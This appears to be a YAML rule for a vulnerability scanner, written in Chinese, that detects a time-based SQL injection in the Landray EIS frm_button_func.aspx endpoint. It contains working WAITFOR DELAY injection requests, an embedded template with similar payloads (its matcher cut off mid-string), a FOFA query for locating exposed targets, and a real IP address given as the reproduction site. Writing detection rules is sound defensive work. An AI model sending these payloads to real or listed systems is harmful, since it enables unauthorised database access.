@@ -1,0 +1,107 @@
+Id:
+VulnIde: 'vuln-Tss-0698-2-2'
+Name: '蓝凌EIS frm_button_func.aspx 存在SQL注入漏洞(可能有误报)'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/frm/frm_button_func.aspx?formid=1%3B1--'
+    PostData: |-
+      - |
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/frm/frm_button_func.aspx?formid=1%3BWAITFOR%20DELAY%20%270:0:2%27--'
+    PostData: |-
+      - |
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 3000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】0x01 漏洞描述
+
+  由于蓝凌EIS智慧协同平台 frm_button_func.aspx接口处未对用户输入的
+
+  SQL语句
+
+  进行过滤或验证导致出现SQL注入漏洞，未经身份验证的攻击者可以利用此漏洞获取数据库敏感信息。
+
+  0x02 漏洞环境
+
+  fofa语法：app="Landray-OA系统"
+
+
+
+
+
+  
+
+  0x03 漏洞复现
+
+  构造payload发送请求
+
+  http://119.23.20.65
+
+  
+
+  0x04 漏洞修复建议
+
+  联系软件厂商更新至最新安全版本
+
+  0x05 工具
+
+
+  id: Landary-EIS-frm-button-func-sqli
+
+  info:
+  name: 蓝凌EIS智慧协同平台-frm-button-func-sql注入
+  author: pitaya
+  severity: high
+
+  http:
+  - raw:
+  - |
+  GET /frm/frm_button_func.aspx?formid=1%3BWAITFOR%20DELAY%20%270:0:2%27-- HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.69 Safari/537.36
+  Connection: close
+  - |
+  GET /frm/frm_button_func.aspx?formid=1%3BWAITFOR%20DELAY%20%270:0:4%27-- HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.69 Safari/537.36
+  Connection: close
+  - |
+  GET /frm/frm_button_func.aspx?formid=1%3BWAITFOR%20DELAY%20%270:0:6%27-- HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.69 Safari/537.36
+  Connection: close
+
+  matchers:
+  - type: dsl
+  dsl:
+  - 'duration_1>=2 &&
+  【判定依据（耗时基线）】第二步带延时 payload（`WAITFOR DELAY '0:0:2'`），耗时 ≥ 第一步基线耗时 + 3000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-14505）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://119.23.20.65'
+PocType: yaml
+PocNum: 2
+Hash: ""
